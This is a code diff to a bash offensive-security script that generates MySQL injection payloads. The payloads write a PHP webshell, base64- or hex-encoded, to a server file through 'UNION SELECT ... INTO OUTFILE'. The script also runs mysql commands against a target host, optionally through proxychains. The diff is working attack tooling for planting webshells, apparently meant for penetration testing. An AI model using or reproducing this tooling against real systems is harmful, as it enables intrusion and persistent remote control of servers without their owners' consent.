@@ -95,7 +95,7 @@ get_blind_sqli_commands() {
 
 get_mysql_injection() {
 
-    if [[ -z "$base64_string" ]] || [[ -z "$hexadecimal_string" ]]; then
+    if [[ -z "$base64_string" ]] && [[ -z "$hexadecimal_string" ]]; then
         if [[ ! -z "$1" ]]; then
             webshell="$1"
         fi    
@@ -104,9 +104,9 @@ get_mysql_injection() {
             webshell=$(cat webshell.php)
         fi
         webshell=$(minimize_script "$webshell")
-        if [[ ! -z $webshell_type ]] || [[ $webshell_type == *"base64"* ]]; then
+        if [[ ! -z $webshell_type ]] && [[ $webshell_type == *"base64"* ]]; then
             base64_string=$(echo "$webshell" | base64 -w 0)
-        elif [[ ! -z $webshell_type ]] || [[ $webshell_type == *"hex"* ]]; then
+        elif [[ ! -z $webshell_type ]] && [[ $webshell_type == *"hex"* ]]; then
             hexadecimal_string=$(echo "$webshell" | xxd -p | tr -d '\n')
         elif [[ -z $webshell_type ]]; then
             hexadecimal_string=$(echo "$webshell" | xxd -p | tr -d '\n')
@@ -163,7 +163,7 @@ get_mysql_injection() {
         webshell_injection="'$webshell'"
     fi
     if [[ ! -z "$sqli_type" ]] && [[ $sqli_type == "union"  ]]; then
-        echo  " UNION SELECT $front_null_values $webshell_injection $back_null_values INTO DUMPFILE '$outfile_location' FIELDS ESCAPED BY ''; -- //"
+        echo  " UNION SELECT $front_null_values $webshell_injection $back_null_values INTO OUTFILE '$outfile_location' FIELDS ESCAPED BY ''; -- //"
               
     elif [[ ! -z "$sqli_type" ]] && [[ $sqli_type == "or"  ]]; then
         echo  " OR (1=1) IN SELECT $webshell_injection INTO OUTFILE '$outfile_location' FIELDS ESCAPED BY ''; -- //"
@@ -239,7 +239,8 @@ run_mysql() {
 
     local sql_cmd=""
     if [[ ! -z $1 ]]; then
-        sql_cmd="-e \"$1\""    
+        echo "$1" > temp.sql
+        sql_cmd=" < temp.sql"   
     fi
     if [[ -z $username ]]; then
         username=root
@@ -263,7 +264,7 @@ run_mysql() {
         proxychain_command="proxychains -q "
     fi
     local mysql_command="${proxychain_command}mysql -u $username -h $target_ip -P $target_port $password_option $mysql_additional_options $sql_cmd" 
-    if ! pgrep -f "mysql -u $username -h $target_ip -P $target_port"; then
+    if [[ ! -z $sql_cmd ]] || ! pgrep -f "mysql -u $username -h $target_ip -P $target_port"; then
         echo "$mysql_command"
         eval "$mysql_command"
     else
